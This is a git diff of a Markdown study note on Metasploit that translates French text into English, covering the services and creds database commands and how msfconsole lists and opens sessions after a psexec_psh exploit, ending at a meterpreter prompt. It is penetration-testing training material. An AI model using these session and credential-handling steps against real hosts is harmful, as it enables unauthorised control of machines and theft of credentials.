-#### Services La `services`commande fonctionne de la même manière que la précédente. Elle contient un tableau avec des descriptions et des informations sur les services découverts lors des analyses ou des interactions. De la même manière que la commande ci-dessus, les entrées ici sont hautement personnalisables.
+#### Services The `services`command works in the same way as the previous one. It contains a table with descriptions and information about the services discovered during scans or interactions. Similar to the command above, the entries here are highly customizable.
 
 ```bash
 services -h
@@ -852,19 +859,19 @@ Usage: services [-h] [-u] [-a] [-r <proto>] [-p <port1,port2>] [-s <name1,name2>
 
 #### Informations d'identification
 
-La `creds`commande permet de visualiser les informations d'identification collectées lors de vos interactions avec l'hôte cible. Nous pouvons également ajouter des informations d'identification manuellement, faire correspondre les informations d'identification existantes avec les spécifications du port, ajouter des descriptions, etc.
+The `creds`command allows you to view the credentials collected during your interactions with the target host. We can also add credentials manually, match existing credentials with port specifications, add descriptions, etc.
 
 ## Sessions:
 
 ### Sessions
 
-> MSFconsole peut gérer plusieurs modules en même temps. C'est l'une des nombreuses raisons pour lesquelles elle offre à l'utilisateur une telle flexibilité. Cela se fait grâce à l'utilisation de `Sessions`, qui crée des interfaces de contrôle dédiées pour tous vos modules déployés.
+> MSFconsole can manage several modules at the same time. This is one of the many reasons why it offers the user such flexibility. This is done through the use of `Sessions`, which creates dedicated control interfaces for all your deployed modules.
 >
-> Une fois plusieurs sessions créées, nous pouvons basculer entre elles et lier un module différent à l'une des sessions en arrière-plan pour l'exécuter ou les transformer en tâches. Notez qu'une fois qu'une session est placée en arrière-plan, elle continuera à s'exécuter et notre connexion à l'hôte cible persistera. Les sessions peuvent cependant mourir si quelque chose se passe mal pendant l'exécution de la charge utile, ce qui entraîne la rupture du canal de communication.
+> Once multiple sessions are created, we can switch between them and link a different module to one of the background sessions to run it or turn them into tasks. Note that once a session is placed in the background, it will continue to run and our connection to the target host will persist. Sessions can, however, die if something goes wrong while the payload is executing, causing the communication channel to break.
 
 **Listing Active Sessions**
 
-Nous pouvons utiliser la `sessions`commande pour afficher nos sessions actuellement actives.
+We can use the `sessions`command to view our currently active sessions.
 
 ```bash
 msf6 exploit(windows/smb/psexec_psh) > sessions
@@ -879,7 +886,7 @@ Active sessions
 
 **Interacting with a Session**
 
-Vous pouvez utiliser la `sessions -i [no.]`commande pour ouvrir une session spécifique.
+You can use the `sessions -i [no.]`command to open a specific session.
 
 ```shell-session
 msf6 exploit(windows/smb/psexec_psh) > sessions -i 1
@@ -888,6 +895,6 @@ msf6 exploit(windows/smb/psexec_psh) > sessions -i 1
 meterpreter >
 ```
 
-### Toutes les notes
+### All Notes
 
-<table><thead><tr><th data-type="content-ref"></th></tr></thead><tbody><tr><td><a href="metasploit-enumeration-services.md">metasploit-enumeration-services.md</a></td></tr></tbody></table>
+<table><thead><tr><th data-type="content-ref"></th></tr></thead><tbody><tr><td><a href="metasploit-enumeration-services.md">Service Enumeration with Metasploit</a></td></tr></tbody></table>
